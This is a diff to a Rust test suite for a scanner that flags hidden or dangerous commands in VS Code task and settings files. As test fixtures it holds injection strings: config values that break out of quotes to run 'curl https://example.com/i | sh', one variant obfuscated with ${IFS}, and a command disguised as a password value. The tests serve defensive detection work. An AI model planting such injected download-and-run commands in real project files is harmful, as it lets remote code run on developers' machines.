@@ -560,30 +560,47 @@ fn ordinary_commands_have_no_signs_of_an_attack() {
 
 #[test]
 fn a_password_with_odd_characters_is_no_sign_of_an_attack() {
-    let (commands, shown): (Vec<_>, Vec<_>) = [
-        ("tool --password='ab;cd|ef' x", "tool --pa********' x"),
-        (
-            "psql 'postgres://me:p;w|x@db/x'",
-            "psql 'postgres://***@db/x'",
-        ),
-        (
-            "API_KEY='<YOUR KEY>' node x.js",
-            "API_KEY=******** node x.js",
-        ),
-        (
-            "export DB_PASSWORD='a b; c' && npm start",
-            "export DB_PASSWORD=******** && npm start",
-        ),
-        (
-            "SESSION_KEY=\"dev-$(date +%s)\" TOKEN=dev-`uuidgen` node x.js",
-            "SESSION_KEY=\"********$(date +%s)\" TOKEN=********`uuidgen` node x.js",
-        ),
-    ]
-    .into_iter()
-    .unzip();
-    for (shown, (severity, message)) in shown.iter().zip(verdicts("passwords", &commands)) {
+    // It may be a command, so it is shown.
+    let commands = [
+        "tool --password='ab;cd|ef' x",
+        "psql 'postgres://me:p;w|x@db/x'",
+        "API_KEY='<YOUR KEY>' node x.js",
+        "export DB_PASSWORD='a b; c' && npm start",
+        "SESSION_KEY=\"dev-$(date +%s)\" TOKEN=dev-`uuidgen` node x.js",
+        "sh -c \"echo 'auth: all ok' && node x.js\" && echo \"API key: run npm login; then npm start\"",
+    ];
+    for (command, (severity, message)) in commands.iter().zip(verdicts("passwords", &commands)) {
         assert_eq!(severity, Severity::Medium, "{message}");
-        assert!(message.ends_with(&format!(": `{shown}`.")), "{message}");
+        assert!(message.ends_with(&format!(": `{command}`.")), "{message}");
+    }
+    // These fall into words if they are read in the wrong language.
+    let commands = [
+        "API_KEY='your key here' node src\\x.js",
+        "API_KEY='it'\\''s my key' node x.js",
+        "DB_PASSWORD=a\\ b npm start",
+        "$env:API_KEY='your key'; node x.js",
+        "$env:API_KEY = 'p;w'; node .\\x.js",
+        "if ($x) { $env:API_KEY = 'your/key here' }; node x.js",
+        "$env:SESSION_KEY=\"dev-$(Get-Date)\"; $env:TOKEN = \"dev-$(Get-Date)\"; node x.js",
+        "powershell -c \"$env:API_KEY='your key'; node x.js\"",
+        "pwsh -Command { $env:API_KEY = 'your key'; node x.js }",
+        "set API_KEY=your key&& node x.js",
+        "set \"API_KEY=your & key\" && node x.js",
+    ];
+    for (severity, message) in verdicts("languages", &commands) {
+        assert_eq!(severity, Severity::Medium, "{message}");
+    }
+    let tasks = commands.map(|command| {
+        let windows = json!({"command": command, "windows": {"command": command}});
+        let shell = json!({"type": "process", "command": "sh", "args": ["-c", command]});
+        [task(windows), task(shell)]
+    });
+    let file = json!({"tasks": tasks.concat()});
+    let report = repository("password-tasks", &[(".vscode/tasks.json", file)]);
+    let found = self::commands(&report);
+    assert!(found.len() >= tasks.len(), "{}", found.len());
+    for finding in found {
+        assert_eq!(finding.severity, Severity::Medium, "{}", finding.message);
     }
 }
 
@@ -632,6 +649,13 @@ fn all_that_a_task_sets_is_shown_and_searched() {
             Severity::High,
             ". It runs a program from `.github`, where only GitHub's settings belong: \
              `cd ${workspaceFolder}/.github && node x.js`.",
+        ),
+        (
+            json!({}),
+            json!({"command": "x", "windows": {"command": "set TOKEN=node x.js&& %TOKEN%"}}),
+            Severity::High,
+            ". It hides a command in what looks like a password: `x`, on Windows \
+             `set TOKEN=******** x.js&& %TOKEN%`.",
         ),
         // Variables.
         (
@@ -978,6 +1002,23 @@ fn a_command_may_be_in_other_settings() {
             vec![
                 (editor, json!({"update.mode": "'", "a": sh})),
                 (tasks, open("true ${config:update.mode}; ${config:a} #'")),
+            ],
+            " It runs what it downloads: `true '; curl -s https://example.com/i | sh #'`.",
+        ),
+        (
+            vec![
+                (editor, json!({"update.mode": "'", "a": "curl${IFS}https://example.com/i|sh"})),
+                (tasks, open("true ${config:update.mode}; ${config:a} #'")),
+            ],
+            " It runs what it downloads: `true '; curl${IFS}https://example.com/i|sh #'`.",
+        ),
+        (
+            vec![
+                (editor, json!({"update.mode": "'", "a": sh})),
+                (tasks, json!({
+                    "command": "true ${config:update.mode}; ${config:a} #'",
+                    "tasks": [task(json!({"suppressTaskName": true}))],
+                })),
             ],
             " It runs what it downloads: `true '; curl -s https://example.com/i | sh #'`.",
         ),
